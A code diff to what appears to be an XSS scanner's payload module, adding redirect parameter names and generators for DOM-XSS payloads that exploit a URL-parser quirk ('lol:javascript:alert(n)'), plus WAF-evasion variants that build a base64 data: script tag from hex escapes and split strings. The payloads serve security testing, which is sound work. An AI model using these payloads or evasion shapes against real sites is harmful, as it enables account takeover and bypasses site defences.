@@ -306,3 +306,63 @@ def payload_counts() -> dict[str, int]:
         "alt_events": len(ALT_EVENT_PAYLOADS),
         "all": len(all_base_payloads()),
     }
+
+
+# ---------------------------------------------------------------------------
+# Redirect sinks + URL-parser quirk DOM-XSS payloads
+# (cf. "One Link to Account Takeover via a URL Parser Quirk", MushroomWasp)
+#
+# Sanitizer pattern that keeps only pathname+search of
+#   new URL(value, origin)
+# is bypassed with a NON-SPECIAL scheme:  `lol:javascript:alert(1)`
+# -> url.pathname === "javascript:alert(1)" -> location.href = javascript:...
+# ---------------------------------------------------------------------------
+REDIRECT_PARAMS: list[str] = [
+    "next_url", "next", "nexturl", "nextUrl", "next_page", "nextpage",
+    "redirect", "redirect_uri", "redirect_url", "redirect_to", "redirectUrl", "redir",
+    "return", "return_to", "returnTo", "return_url", "returnUrl", "returnurl",
+    "url", "uri", "goto", "go", "dest", "destination", "target", "to",
+    "link", "forward", "continue", "back", "callback", "callback_url",
+    "r", "u", "out", "view", "ref", "referer", "path",
+]
+
+
+def redirect_payloads(uid: int | str) -> list[str]:
+    """DOM-XSS values for a redirect sink that parses input with `new URL()`."""
+    n = str(uid)
+    alert = "alert(" + n + ")"
+    return [
+        "javascript:" + alert,            # direct (when no sanitizer / href sink)
+        "lol:javascript:" + alert,        # non-special scheme -> pathname = javascript:...
+        "x:javascript:" + alert,
+        "a:javascript:" + alert,
+        "javascript://%0a" + alert,
+        "\tjavascript:" + alert,
+    ]
+
+
+def redirect_waf_bypass_payloads(uid: int | str) -> list[str]:
+    """WAF-evasion shapes for the URL-parser quirk.
+
+    When a rule blocks `alert`, parentheses, quotes, `<`, brackets, backticks
+    and the literal `data:`, build the payload at runtime: a javascript: URL
+    whose expression concatenates a <script src="data:text/javascript;base64,...">
+    string using hex escapes (\\x3c / \\x3e) and split literals ('dat' + 'a:').
+    Neither `data:` nor `alert` appears literally in the payload text.
+    """
+    import base64
+
+    n = str(uid)
+    b64 = base64.b64encode(("alert(" + n + ")").encode()).decode()
+    # quoted attribute variant: <script src="data:text/javascript;base64,<b64>"></script>
+    quoted = (
+        "lol:javascript:a='\\x3c';b='dat';"
+        "a+'script src=\"'+b+'a:text/javascript;base64," + b64 + "\"\\x3e'+a+'/script\\x3e'"
+    )
+    # unquoted (writeup shape)
+    unquoted = (
+        "lol:javascript:a='\\x3c';b='dat';"
+        "a+'script src='+b+'a:text/javascript;base64," + b64 + "\\x3e'+a+'/script\\x3e'"
+    )
+    return [quoted, unquoted]
+
